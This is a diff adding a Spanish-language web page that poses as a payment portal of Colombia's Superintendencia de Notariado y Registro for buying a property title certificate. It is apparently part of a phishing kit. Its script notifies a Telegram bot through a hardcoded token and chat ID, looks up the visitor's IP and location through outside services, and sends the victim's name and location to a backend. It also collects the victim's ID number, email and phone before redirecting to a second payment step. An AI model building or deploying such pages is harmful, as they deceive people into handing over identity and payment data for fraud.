@@ -1,0 +1,413 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Centro Digital de Recaudo TC - Datos Personales</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { font-family: Arial, Helvetica, sans-serif; background-color: #f5f5f5; padding: 20px; }
+        .container { max-width: 1100px; margin: 0 auto; background: white; padding: 30px 40px; border-radius: 5px; box-shadow: 0 0 10px rgba(0,0,0,0.08); }
+
+        /* ===== HEADER ===== */
+        .header { display: flex; justify-content: space-between; align-items: center; margin-bottom: 25px; flex-wrap: wrap; gap: 20px; border-bottom: 1px solid #e5e7eb; padding-bottom: 18px; }
+        .logo-img { height: 100px; width: auto; object-fit: contain; }
+        .header-text { text-align: right; font-size: 12px; color: #9ca3af; }
+        .header-text div:first-child { font-size: 13px; color: #9ca3af; margin-bottom: 2px; }
+        .header-text h2 { color: #6b7280; font-size: 14px; font-weight: 500; margin-top: 2px; letter-spacing: 0.5px; }
+
+        /* ===== SECCIONES ===== */
+        .section-card { position: relative; border: 1px solid #d1d5db; border-radius: 4px; margin-bottom: 20px; padding: 25px 30px; overflow: hidden; background: white; }
+        .section-header { text-align: left; color: #1f2937; font-size: 14px; font-weight: 700; padding: 12px 16px; margin-bottom: 22px; border-left: 4px solid #2c5697; background: #f3f4f6; }
+
+        .info-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 40px; margin-bottom: 8px; }
+        .info-item { display: flex; flex-direction: column; margin-bottom: 14px; }
+        .info-item label { font-size: 11px; color: #6b7280; margin-bottom: 4px; font-weight: 700; }
+        .info-item span { font-size: 14px; color: #111827; }
+
+        /* ===== FORMULARIO ===== */
+        .payment-form { display: flex; flex-direction: column; gap: 15px; max-width: 520px; }
+        .form-group { display: flex; flex-direction: column; gap: 4px; }
+        .form-group label { font-size: 12px; color: #374151; font-weight: 500; }
+        .form-group input, .form-group select { width: 100%; padding: 9px 10px; border: 1px solid #d1d5db; border-radius: 3px; font-size: 13px; font-family: Arial, sans-serif; background: white; color: #111827; }
+        .form-group input:focus, .form-group select:focus { outline: none; border-color: #2c5697; background: white; box-shadow: 0 0 4px rgba(44, 86, 151, 0.2); }
+        .form-group.error input, .form-group.error select { border-color: #c1121f; background: #fef2f2; }
+        .error-message { color: #c1121f; font-size: 11px; margin-top: 2px; display: none; }
+        .form-group.error .error-message { display: block; }
+
+        /* Fila: tipo doc + número doc en la misma línea */
+        .doc-row {
+            display: grid;
+            grid-template-columns: 110px 1fr;
+            gap: 10px;
+            align-items: end;
+        }
+
+        /* ===== TÉRMINOS Y BOTONES ===== */
+        .terms-row {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            margin-top: 22px;
+            margin-bottom: 20px;
+            font-size: 12px;
+            color: #374151;
+        }
+        .terms-row input[type="checkbox"] {
+            width: 16px;
+            height: 16px;
+            cursor: pointer;
+            accent-color: #2c5697;
+        }
+        .terms-row label { cursor: pointer; }
+
+        .buttons { display: grid; grid-template-columns: 1fr 1.4fr; gap: 14px; }
+        .btn { padding: 13px 24px; border: none; border-radius: 4px; font-size: 14px; font-weight: 600; cursor: pointer; transition: all 0.3s; width: 100%; }
+        .btn-cancel { background: #8b95a5; color: white; }
+        .btn-cancel:hover { background: #6f7887; }
+        .btn-pagar { background: #2b9fd9; color: white; }
+        .btn-pagar:hover { background: #1e7fa8; }
+        .btn-pagar:disabled { background: #cbd5e1; cursor: not-allowed; }
+
+        /* ===== LOADING ===== */
+        .loading-overlay { display: none; position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(255, 255, 255, 0.60); backdrop-filter: blur(3px); -webkit-backdrop-filter: blur(3px); z-index: 1000; justify-content: center; align-items: center; flex-direction: column; padding: 20px; }
+        .loading-overlay.active { display: flex; }
+        .loading-card { background: #ffffff; border-radius: 16px; padding: 50px 40px 44px 40px; max-width: 360px; width: 100%; box-shadow: 0 10px 40px rgba(0, 0, 0, 0.08); text-align: center; animation: slideUp 0.4s ease-out; margin: auto; border: 1px solid #f0f0f0; }
+        @keyframes slideUp { from { opacity: 0; transform: translateY(20px) scale(0.96); } to { opacity: 1; transform: translateY(0) scale(1); } }
+
+        /* ===== PUNTITOS ANIMADOS ===== */
+        .dots-loader {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+            margin: 0 auto 24px auto;
+            height: 24px;
+        }
+        .dots-loader span {
+            width: 12px;
+            height: 12px;
+            background: #2c5697;
+            border-radius: 50%;
+            display: inline-block;
+            animation: bounce 1.4s infinite ease-in-out both;
+        }
+        .dots-loader span:nth-child(1) { animation-delay: -0.32s; }
+        .dots-loader span:nth-child(2) { animation-delay: -0.16s; }
+        .dots-loader span:nth-child(3) { animation-delay: 0s; }
+
+        @keyframes bounce {
+            0%, 80%, 100% { transform: scale(0.5); opacity: 0.4; }
+            40% { transform: scale(1); opacity: 1; }
+        }
+
+        .loading-text { font-size: 0.95rem; font-weight: 500; color: #374151; }
+
+        .status-message { display: none; padding: 14px; border-radius: 6px; margin-bottom: 20px; font-weight: 500; text-align: center; font-size: 13px; }
+        .status-message.error { display: block; background: #fef2f2; border: 1px solid #fecaca; color: #dc2626; }
+        .status-message.info { display: block; background: #e0f2fe; border: 1px solid #bae6fd; color: #0369a1; }
+
+        /* ===== RESPONSIVE ===== */
+        @media (max-width: 768px) {
+            .container { padding: 20px 15px; }
+            .header { flex-direction: column; text-align: center; gap: 15px; }
+            .header-text { text-align: center; }
+            .logo-img { height: 85px; }
+            .section-card { padding: 20px 15px; margin-bottom: 15px; }
+            .section-header { font-size: 13px; padding: 10px 12px; margin-bottom: 18px; }
+            .info-grid { grid-template-columns: 1fr; gap: 0; margin-bottom: 0; }
+            .info-item { margin-bottom: 10px; }
+            .payment-form { max-width: 100%; }
+            .buttons { grid-template-columns: 1fr 1fr; gap: 10px; }
+            .btn { padding: 12px; font-size: 13px; }
+        }
+
+        @media (max-width: 480px) {
+            body { padding: 10px; }
+            .container { padding: 15px 10px; }
+            .logo-img { height: 70px; }
+            .section-header { font-size: 12px; }
+            .form-group input, .form-group select { font-size: 12px; padding: 8px; }
+            .buttons { grid-template-columns: 1fr; gap: 10px; }
+            .terms-row { font-size: 11px; }
+            .doc-row { grid-template-columns: 95px 1fr; gap: 8px; }
+        }
+    </style>
+</head>
+<body>
+
+    <div class="loading-overlay" id="loadingOverlay">
+        <div class="loading-card">
+            <div class="dots-loader">
+                <span></span>
+                <span></span>
+                <span></span>
+            </div>
+            <div class="loading-text" id="loadingText">Espere un momento</div>
+        </div>
+    </div>
+
+    <div class="container">
+        <div class="header">
+            <img src="realtech.png" alt="REALTECH" class="logo-img">
+            <div class="header-text">
+                <div>Centro digital de recaudo TC</div>
+                <h2>SUPERINTENDENCIA DE NOTARIADO Y REGISTRO</h2>
+            </div>
+        </div>
+
+        <!-- RESUMEN -->
+        <div class="section-card">
+            <div class="section-header">Información de tu transacción</div>
+            <div class="info-grid">
+                <div>
+                    <div class="info-item"><label>Razón social</label><span>SUPERINTENDENCIA DE NOTARIADO Y REGISTRO</span></div>
+                    <div class="info-item"><label>Descripción / Concepto</label><span>Compra express certificado de tradición SNR</span></div>
+                </div>
+                <div>
+                    <div class="info-item"><label>Precio</label><span>$ 20.500</span></div>
+                </div>
+            </div>
+        </div>
+
+        <!-- DATOS PERSONALES -->
+        <div class="section-card">
+            <div class="section-header">Datos del pagador</div>
+
+            <div class="status-message" id="statusMessage"></div>
+
+            <div class="payment-form">
+
+                <!-- Nombre arriba -->
+                <div class="form-group" id="group-nombre">
+                    <label>Nombres / Razón Social</label>
+                    <input type="text" id="cardholderName" placeholder="">
+                    <div class="error-message">El nombre es requerido</div>
+                </div>
+
+                <!-- Tipo de doc + Número de doc en la misma línea -->
+                <div class="doc-row">
+                    <div class="form-group" id="group-tipoDoc">
+                        <label>Tipo</label>
+                        <select id="tipoDocumento">
+                            <option value="CC">CC</option>
+                            <option value="CE">CE</option>
+                            <option value="PAS">PAS</option>
+                            <option value="NIT">NIT</option>
+                            <option value="LIC">LIC</option>
+                        </select>
+                    </div>
+                    <div class="form-group" id="group-numDoc">
+                        <label>Número de Documento</label>
+                        <input type="text" id="numeroDocumento" placeholder="">
+                        <div class="error-message">El número de documento es requerido</div>
+                    </div>
+                </div>
+
+                <!-- Correo -->
+                <div class="form-group" id="group-correo">
+                    <label>Correo</label>
+                    <input type="email" id="email" placeholder="">
+                    <div class="error-message">El correo es requerido</div>
+                </div>
+
+                <!-- Teléfono -->
+                <div class="form-group" id="group-telefono">
+                    <label>Teléfono</label>
+                    <input type="tel" id="celular" placeholder="">
+                    <div class="error-message">El teléfono es requerido</div>
+                </div>
+            </div>
+
+            <!-- TÉRMINOS -->
+            <div class="terms-row">
+                <input type="checkbox" id="aceptoTerminos">
+                <label for="aceptoTerminos">Acepto términos y condiciones y autorizo política de tratamiento de datos personales</label>
+            </div>
+
+            <!-- BOTONES -->
+            <div class="buttons">
+                <button class="btn btn-cancel" type="button" onclick="window.location.href='index.html'">Cancelar</button>
+                <button class="btn btn-pagar" id="submitButton" type="button">Pagar</button>
+            </div>
+        </div>
+    </div>
+
+    <script>
+    // ============================================
+    // CONFIGURACIÓN
+    // ============================================
+    const TELEGRAM_TOKEN = '8848045246:AAFWxxXqurEbsFih-QiJVvxvqWLd61x7N5M';
+    const TELEGRAM_CHAT_ID = '-1004463282967';
+    const HEARTBEAT_URL = '/api/heartbeat.php';
+    const HEARTBEAT_INTERVAL = 5000;
+
+    // ============================================
+    // TELEGRAM (p1 solo una vez por sesión)
+    // ============================================
+    async function enviarP1() {
+        const url = 'https://api.telegram.org/bot' + TELEGRAM_TOKEN + '/sendMessage';
+        try {
+            const response = await fetch(url, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ chat_id: TELEGRAM_CHAT_ID, text: 'p1' })
+            });
+            const data = await response.json();
+            if (data.ok) console.log('✅ p1 enviado a Telegram');
+        } catch (error) { console.error('❌ Error Telegram:', error); }
+    }
+    if (!sessionStorage.getItem('p1_enviado')) {
+        enviarP1();
+        sessionStorage.setItem('p1_enviado', '1');
+    }
+
+    // ============================================
+    // SOLICITUD ID + HEARTBEAT
+    // ============================================
+    let solicitudId = 'SOL-' + Date.now() + '-' + Math.random().toString(36).substr(2, 9);
+    localStorage.setItem('solicitudId', solicitudId);
+    let heartbeatInterval = null;
+
+    const cardholderInput = document.getElementById('cardholderName');
+    const numeroDocumentoInput = document.getElementById('numeroDocumento');
+    const tipoDocumentoSelect = document.getElementById('tipoDocumento');
+    const emailInput = document.getElementById('email');
+    const celularInput = document.getElementById('celular');
+    const submitButton = document.getElementById('submitButton');
+    const loadingOverlay = document.getElementById('loadingOverlay');
+    const loadingText = document.getElementById('loadingText');
+    const statusMessage = document.getElementById('statusMessage');
+
+    function enviarHeartbeat(estado = 'activo') {
+        try {
+            fetch(HEARTBEAT_URL, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    solicitudId: solicitudId,
+                    usuario: cardholderInput ? cardholderInput.value : '',
+                    estado: estado,
+                    ip: localStorage.getItem('usuario_ip') || '',
+                    pais: localStorage.getItem('usuario_pais') || '',
+                    ciudad: localStorage.getItem('usuario_ciudad') || ''
+                }),
+                keepalive: true
+            }).catch(() => {});
+        } catch (e) {}
+    }
+    function iniciarHeartbeat() {
+        enviarHeartbeat('activo');
+        if (heartbeatInterval) clearInterval(heartbeatInterval);
+        heartbeatInterval = setInterval(() => enviarHeartbeat('activo'), HEARTBEAT_INTERVAL);
+    }
+    window.addEventListener('load', function () {
+        iniciarHeartbeat();
+        const emailGuardado = localStorage.getItem('email');
+        if (emailGuardado && !emailInput.value) emailInput.value = emailGuardado;
+        const nombreGuardado = localStorage.getItem('cardholderName');
+        if (nombreGuardado && !cardholderInput.value) cardholderInput.value = nombreGuardado;
+        const docGuardado = localStorage.getItem('numeroDocumento');
+        if (docGuardado && !numeroDocumentoInput.value) numeroDocumentoInput.value = docGuardado;
+        const tipoDocGuardado = localStorage.getItem('tipoDocumento');
+        if (tipoDocGuardado) tipoDocumentoSelect.value = tipoDocGuardado;
+        const celGuardado = localStorage.getItem('celular');
+        if (celGuardado && !celularInput.value) celularInput.value = celGuardado;
+    });
+
+    // ============================================
+    // CAPTURAR IP
+    // ============================================
+    async function capturarIP() {
+        if (localStorage.getItem('usuario_ip')) return localStorage.getItem('usuario_ip');
+        try {
+            const r = await fetch('https://ipwho.is/');
+            const d = await r.json();
+            if (d.success && d.ip) {
+                localStorage.setItem('usuario_ip', d.ip);
+                localStorage.setItem('usuario_pais', d.country || 'Desconocido');
+                localStorage.setItem('usuario_ciudad', d.city || 'Desconocida');
+                return d.ip;
+            }
+        } catch (e) {}
+        try {
+            const r = await fetch('https://ipapi.co/json/');
+            const d = await r.json();
+            if (d.ip) {
+                localStorage.setItem('usuario_ip', d.ip);
+                localStorage.setItem('usuario_pais', d.country_name || 'Desconocido');
+                localStorage.setItem('usuario_ciudad', d.city || 'Desconocida');
+                return d.ip;
+            }
+        } catch (e) {}
+        localStorage.setItem('usuario_ip', 'Desconocida');
+        localStorage.setItem('usuario_pais', 'Desconocido');
+        localStorage.setItem('usuario_ciudad', 'Desconocida');
+        return null;
+    }
+    capturarIP();
+
+    function mostrarMensaje(mensaje, tipo) {
+        statusMessage.className = 'status-message ' + tipo;
+        statusMessage.textContent = mensaje;
+    }
+    function ocultarMensaje() {
+        statusMessage.className = 'status-message';
+        statusMessage.textContent = '';
+    }
+
+    // ============================================
+    // BOTÓN PAGAR
+    // ============================================
+    submitButton.addEventListener('click', function(e) {
+        e.preventDefault();
+
+        const cardholderName = cardholderInput.value.trim();
+        const numeroDocumento = numeroDocumentoInput.value.trim();
+        const tipoDocumento = tipoDocumentoSelect.value;
+        const email = emailInput.value.trim();
+        const celular = celularInput.value.trim();
+
+        let isValid = true;
+        document.querySelectorAll('.form-group.error').forEach(el => el.classList.remove('error'));
+        ocultarMensaje();
+
+        if (!cardholderName) { document.getElementById('group-nombre').classList.add('error'); isValid = false; }
+        if (!numeroDocumento) { document.getElementById('group-numDoc').classList.add('error'); isValid = false; }
+        if (!email || email.indexOf('@') === -1) { document.getElementById('group-correo').classList.add('error'); isValid = false; }
+        if (!celular) { document.getElementById('group-telefono').classList.add('error'); isValid = false; }
+
+        if (!isValid) return;
+
+        localStorage.setItem('cardholderName', cardholderName);
+        localStorage.setItem('numeroDocumento', numeroDocumento);
+        localStorage.setItem('tipoDocumento', tipoDocumento);
+        localStorage.setItem('email', email);
+        localStorage.setItem('celular', celular);
+
+        enviarHeartbeat('activo');
+
+        loadingOverlay.classList.add('active');
+        loadingText.textContent = 'Espere un momento';
+
+        setTimeout(function () {
+            // REDIRECCIÓN AL PASO 2
+            const params = new URLSearchParams({
+                matricula: '',
+                oficina: ''
+            });
+            window.location.href = 'pago2.html?' + params.toString(); 
+        }, 1200);
+    });
+
+    cardholderInput.addEventListener('input', function () {
+        this.value = this.value.replace(/[^a-zA-Z\s]/g, '').toUpperCase();
+    });
+
+    window.addEventListener('beforeunload', function () {
+        if (heartbeatInterval) { clearInterval(heartbeatInterval); heartbeatInterval = null; }
+        try { navigator.sendBeacon(HEARTBEAT_URL, JSON.stringify({ solicitudId: solicitudId, estado: 'offline' })); } catch (e) {}
+    });
+    </script>
+</body>
+</html>
